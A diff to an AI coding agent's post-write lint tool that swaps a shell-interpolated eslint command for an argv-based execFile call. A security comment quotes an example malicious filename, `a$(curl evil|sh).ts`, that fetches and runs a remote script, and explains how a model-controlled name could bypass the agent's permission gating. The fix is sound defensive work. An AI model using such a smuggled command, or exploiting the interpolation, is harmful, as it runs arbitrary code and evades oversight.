@@ -1,7 +1,11 @@
 import * as path from 'node:path';
 import * as fs from 'node:fs/promises';
+import { execFile, type ExecFileOptionsWithStringEncoding } from 'node:child_process';
+import { promisify } from 'node:util';
 import type { Tool, ToolContext } from './types';
 import type { VerifyStage } from '@shared/types';
+
+const execFileAsync = promisify(execFile);
 
 /**
  * Marker format contract (renderer must match this exactly):
@@ -28,63 +32,126 @@ interface VerifyFixPayload {
  * Only typecheck and lint are run (not tests) — tests are too slow for an
  * inline post-write check. The agent can run tests explicitly via run_tests.
  */
-async function autoVerifyAfterWrite(
-  relPath: string,
-  ctx: ToolContext,
-): Promise<string> {
-  if (!ctx.terminal) return '';
+async function fileExists(p: string): Promise<boolean> {
+  try {
+    await fs.access(p);
+    return true;
+  } catch {
+    return false;
+  }
+}
+
+const ESLINT_CONFIG_NAMES = [
+  'eslint.config.js', 'eslint.config.mjs', 'eslint.config.cjs', 'eslint.config.ts',
+  '.eslintrc.js', '.eslintrc.cjs', '.eslintrc.json', '.eslintrc.yaml', '.eslintrc.yml', '.eslintrc',
+];
+
+async function hasEslintConfig(cwd: string): Promise<boolean> {
+  for (const name of ESLINT_CONFIG_NAMES) {
+    if (await fileExists(path.join(cwd, name))) return true;
+  }
+  try {
+    const pkg = JSON.parse(await fs.readFile(path.join(cwd, 'package.json'), 'utf-8')) as {
+      eslintConfig?: unknown;
+    };
+    if (pkg.eslintConfig) return true;
+  } catch {
+    /* no package.json / unparseable — fall through */
+  }
+  return false;
+}
+
+function parseLintErrorCount(output: string): number | undefined {
+  try {
+    const start = output.indexOf('[');
+    if (start === -1) return undefined;
+    const parsed = JSON.parse(output.slice(start)) as Array<{ errorCount?: number }>;
+    return parsed.reduce((sum, f) => sum + (f.errorCount ?? 0), 0);
+  } catch {
+    return undefined;
+  }
+}
+
+/**
+ * Fast post-write lint check — runs the project's own ESLint on the single
+ * file just written and flags its error count via the verify-fix marker.
+ *
+ * SECURITY: the file path is passed as a literal argv entry through execFile
+ * (shell:false). The old path ran `ctx.terminal.run("npx eslint \"${relPath}\"")`,
+ * interpolating the MODEL-CONTROLLED filename straight into a shell command —
+ * a name like `a$(curl evil|sh).ts` executed arbitrary shell, bypassing the
+ * diff/permission gating entirely. argv invocation closes that hole.
+ *
+ * SCOPE: only TS/JS files, and only when the workspace actually has an ESLint
+ * config (non-JS repos used to get spurious "you broke lint" markers). The old
+ * full-project `tsc --noEmit` after every edit (up to 2 min, and dead now that
+ * Monaco is gone) was dropped from the inline path — the agent runs run_tsc /
+ * run_eslint explicitly for a full pass.
+ */
+const ESLINT_TIMEOUT_MS = 60_000;
+const ESLINT_MAX_BUFFER = 16 * 1024 * 1024;
+
+/**
+ * Build the argv-form ESLint invocation. Two invariants this locks:
+ *
+ *  - SECURITY: the model-controlled path is a single literal argv entry (never
+ *    a shell word), which is what closes the command-injection hole.
+ *  - CORRECTNESS: `process.execPath` is the running binary — under Electron that
+ *    is the Electron executable, which only behaves as plain Node when
+ *    ELECTRON_RUN_AS_NODE is set. Without it, `electron eslint.js` boots a whole
+ *    Electron app (heavy, and on a headless host with no display it fails to
+ *    start at all) so the post-write lint silently produced nothing. Forcing
+ *    RUN_AS_NODE runs eslint.js as pure Node in both the app and the CLI.
+ */
+export function buildEslintInvocation(
+  absPath: string,
+  eslintJs: string,
+  cwd: string,
+  signal?: AbortSignal,
+): { file: string; args: string[]; options: ExecFileOptionsWithStringEncoding } {
+  return {
+    file: process.execPath,
+    args: [eslintJs, '--format', 'json', absPath],
+    options: {
+      cwd,
+      encoding: 'utf8',
+      timeout: ESLINT_TIMEOUT_MS,
+      signal,
+      maxBuffer: ESLINT_MAX_BUFFER,
+      env: { ...process.env, ELECTRON_RUN_AS_NODE: '1' },
+    },
+  };
+}
+
+async function autoVerifyAfterWrite(relPath: string, ctx: ToolContext): Promise<string> {
   const cwd = ctx.workspace.getRoot();
   if (!cwd) return '';
+  if (!/\.(ts|tsx|js|jsx|mjs|cjs)$/i.test(relPath)) return '';
+  if (!(await hasEslintConfig(cwd))) return '';
 
-  const stages: VerifyStage[] = ['typecheck', 'lint'];
-  const failures: VerifyFixPayload['failures'] = [];
+  const eslintJs = path.join(cwd, 'node_modules', 'eslint', 'bin', 'eslint.js');
+  if (!(await fileExists(eslintJs))) return '';
 
-  const parseErrorCount = (stage: VerifyStage, output: string): number | undefined => {
-    const clean = output.replace(/\x1b\[[0-9;]*[a-zA-Z]/g, ''); // strip ANSI
-    if (stage === 'typecheck') {
-      const matches = clean.match(/error TS\d+/g);
-      return matches ? matches.length : undefined;
-    }
-    if (stage === 'lint') {
-      try {
-        const jsonStart = clean.indexOf('[');
-        if (jsonStart === -1) return undefined;
-        const parsed = JSON.parse(clean.slice(jsonStart)) as Array<{ errorCount?: number }>;
-        return parsed.reduce((sum, f) => sum + (f.errorCount ?? 0), 0);
-      } catch {
-        return undefined;
-      }
-    }
-    return undefined;
-  };
-
-  const commands: Record<VerifyStage, string> = {
-    typecheck: 'npx tsc --noEmit --pretty false',
-    lint: `npx eslint --format json "${relPath.replace(/\\/g, '/')}"`,
-    tests: '',
-    custom: '',
-  };
-
-  for (const stage of stages) {
-    try {
-      const result = await ctx.terminal.run(commands[stage], cwd, {
-        signal: ctx.signal,
-        timeoutMs: 60_000,
-      });
-      if (result.timedOut || result.code === 0) continue;
-      const count = parseErrorCount(stage, result.output);
-      // Only flag when we actually detected errors, not just non-zero exit.
-      if (count === undefined || count > 0) {
-        failures.push({ stage, errorCount: count });
-      }
-    } catch {
-      // Terminal spawn failure — skip stage silently.
-    }
+  // Absolute, workspace-hardened path handed to eslint as a single literal arg.
+  const absPath = ctx.workspace.resolvePath(relPath);
+  const { file, args, options } = buildEslintInvocation(absPath, eslintJs, cwd, ctx.signal);
+  let output = '';
+  try {
+    const { stdout } = await execFileAsync(file, args, options);
+    output = stdout;
+  } catch (err) {
+    // ESLint exits non-zero when it finds errors — its JSON report is still on
+    // stdout. A genuine spawn failure yields nothing parseable → nothing flagged.
+    output = String((err as { stdout?: string }).stdout ?? '');
   }
 
-  if (failures.length === 0) return '';
+  const count = parseLintErrorCount(output);
+  if (count === undefined || count === 0) return '';
 
-  const payload: VerifyFixPayload = { path: relPath, failures };
+  const payload: VerifyFixPayload = {
+    path: relPath,
+    failures: [{ stage: 'lint' as VerifyStage, errorCount: count }],
+  };
   return `\n\n<!--vlm:verify-fix\n${JSON.stringify(payload)}\n-->`;
 }
 
